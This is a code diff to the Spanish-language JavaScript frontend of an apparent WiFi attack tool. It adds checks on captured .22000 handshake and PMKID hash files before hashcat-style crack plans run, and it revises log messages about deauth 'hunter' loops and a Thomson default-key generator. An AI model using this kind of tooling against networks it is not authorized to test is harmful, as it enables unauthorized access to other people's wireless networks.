-            if (!r || !r.success) log('[AIC] sin material en este intento (revisa el panel «AIC8800D80»).', 'warn');
+            if (!r || !r.success) log('[AIC] sin material en este intento; pulsa Atacar para reintentar (cliente o clientless).', 'warn');
           } else {
             log('[AIC] falta SSID o canal: el handshake de 1 paso necesita ambos (red oculta: escribe el SSID).', 'warn');
           }
@@ -3696,9 +3978,17 @@ const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durati
     if (hashFile && !cracked) {
       try {
         const s = await window.__invoke('inspect_hash', { hashPath: hashFile });
-        log(`[inspect] total=${s.total} PMKID=${s.pmkid} challenge=${s.challenge} authorized=${s.authorized} ESSID=${(s.essids||[]).join(',')||'?'}`, 'info');
-      } catch (e) { log('[inspect] ' + e, 'warn'); }
-
+        if (!s || (!(s.total > 0) && !((s.pmkid || 0) > 0) && !((s.challenge || 0) > 0))) {
+          log('[crack] saltado: el .22000 no tiene lineas WPA*01/WPA*02 validas (' + hashFile + ').', 'warn');
+          hashFile = '';
+        } else {
+          log('[inspect] total=' + s.total + ' PMKID=' + s.pmkid + ' challenge=' + s.challenge + ' authorized=' + s.authorized + ' ESSID=' + ((s.essids||[]).join(',')||'?'), 'info');
+        }
+      } catch (e) {
+        log('[inspect] ' + e + ' - no se lanza el crack sobre un .22000 no legible.', 'warn');
+        hashFile = '';
+      }
+      if (hashFile) {
       setStage('Probando contraseñas (plan dirigido)…', 65);
       log('[crack] Plan: keygen (si aplica) → máscaras → diccionarios/reglas → PCFG (-a 4, hashcat v8+ si disponible) → candidatas detectadas (p.ej. exports PassGAN/PassGPT en tools/) → externo opcional. Se detiene en .cracked real.', 'info');
       currentAttackId = 'crack_plan';
@@ -3724,6 +4014,7 @@ const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '
         }
       } catch (e) { log('[crack] ' + e, 'error'); }
       if (currentAttackId === 'crack_plan') currentAttackId = null;
+    }
     } else if (!cracked) {
       log('Sin hash crackeable: no se ejecuta el crack. Requisitos: captura con PMKID/handshake en el canal del AP (o proporciona un .22000/.pcap, p.ej. de Pwnagotchi).', 'warn');
       if (ssid) {
@@ -3761,7 +4052,16 @@ const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '
       const started = await window.maybeStartAutoHunt(bssid, ssid, ch);
       if (started) log('[auto-caza] cazador en bucle: sigue intentando deauth + watcher EAPOL.', 'ok');
     } else resumeHunterIfPaused();
-    log(cracked ? '✅ Ataque finalizado: clave encontrada (ver logs/.cracked).' : (stopped ? '⏹ Ataque detenido.' : 'Ataque finalizado. Revisa los logs: captura/hash/candidatas determinan el resultado.'), cracked ? 'ok' : 'warn');
+    log(cracked
+        ? '✅ Ataque finalizado: clave encontrada (ver logs/.cracked).'
+        : (stopped
+            ? '⏹ Ataque detenido.'
+            // NO confundir con `[cazador-aic]`: este mensaje es del ataque manual
+            // (simpleAttack/iaAttack); el cazador automático sigue en `[cazador-aic]`.
+            : (window._aicHuntActive
+                ? 'Ataque manual finalizado; [cazador-aic] sigue en bucle (Detener para pararlo).'
+                : 'Ataque finalizado. Revisa los logs: captura/hash/candidatas determinan el resultado.')),
+        cracked ? 'ok' : 'warn');
   }
 };
 
@@ -4145,7 +4445,7 @@ window.keygenRun = async function () {
     if (det.success && /thomson/i.test(det.output || '')) {
       const maxRaw = parseInt(valOrEmpty($('keygen-max').value));
       const maxKeys = (maxRaw >= 1 && maxRaw <= 50) ? maxRaw : 5;
-      log(`Thomson detectado: búsqueda completa (máx. ${maxKeys}, ~21.8M hashes con threads)…`, 'info');
+      log(`Thomson detectado: búsqueda completa (máx. ${maxKeys} claves)…`, 'info');
       return invokeAttack('thomson_run', { ssid, bssid, maxKeys });
     }
     const r = await window.__invoke('keygen_run', { ssid, bssid });
@@ -5102,3 +5402,4 @@ window.usbRawHandshake = async function () {
   }
 };
 
+_restorePersistedLogs();
